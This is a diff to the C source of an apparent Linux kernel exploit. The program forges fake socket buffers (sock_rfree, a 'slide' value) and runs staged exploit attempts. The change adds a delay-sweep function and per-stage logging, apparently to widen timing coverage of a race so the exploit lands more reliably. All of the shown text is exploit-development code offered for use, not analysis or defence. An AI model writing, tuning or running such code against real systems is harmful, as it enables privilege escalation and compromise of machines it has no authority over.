@@ -2251,6 +2251,16 @@ static void full_fill_fake_skb(unsigned char *blob, size_t fake,
 enum o3x_write_mode { O3X_MODE_CAP = 1, O3X_MODE_ENFORCE = 2 };
 static enum o3x_write_mode g_o3x_mode = O3X_MODE_CAP;
 
+static unsigned int o3x_stage_delay(unsigned int base, unsigned int stage)
+{
+	unsigned int sweep = ((stage + 1U) / 2U) * 2U;
+	if (sweep == 0U)
+		return base;
+	if ((stage & 1U) != 0U)
+		return base + sweep;
+	return base > sweep ? base - sweep : 1U;
+}
+
 static void full_build_fake_blob(unsigned char *blob, uint64_t slide)
 {
 	uint64_t sock_rfree;
@@ -3595,6 +3605,9 @@ int main(int argc, char **argv)
 				cpu_ring[1], cpu_ring[2], cpu_ring[3], cpu_ring[0], slide);
 			for (stage_index = 0; stage_index < FULL_FINAL_MAX_STAGES; stage_index++) {
 				unsigned int rotation = stage_index + 2U;
+				config.delay_us = o3x_stage_delay(exp_delay, stage_index);
+				printf("O3X_STAGE mode=enforce index=%u delay=%u\n", stage_index, config.delay_us);
+				fflush(stdout);
 				if (full_run_exploit_stage(&exploit_stages[stage_index], stage_index, false, &config, filter,
 					cpu_ring[rotation & 3U], cpu_ring[(rotation + 1U) & 3U], cpu_ring[(rotation + 2U) & 3U], cpu_ring[(rotation + 3U) & 3U], slide)) {
 					hit = true;
@@ -3615,12 +3628,16 @@ int main(int argc, char **argv)
 	g_port_bias += 1024U;
 	printf("O3X_PHASE cap begin bias=%u uid=%u\n", g_port_bias, (unsigned)getuid());
 	fflush(stdout);
+	config.delay_us = exp_delay;
 	(void)full_run_exploit_stage(&warmup_stage, 0U, true, &config, filter,
 				     cpu_ring[1], cpu_ring[2], cpu_ring[3],
 				     cpu_ring[0], slide);
 	for (stage_index = 0; stage_index < FULL_FINAL_MAX_STAGES; stage_index++) {
 		unsigned int rotation = stage_index + 2U;
 
+		config.delay_us = o3x_stage_delay(exp_delay, stage_index);
+		printf("O3X_STAGE mode=cap index=%u delay=%u\n", stage_index, config.delay_us);
+		fflush(stdout);
 		if (full_run_exploit_stage(&exploit_stages[stage_index],
 					   stage_index, false, &config, filter,
 					   cpu_ring[rotation & 3U],
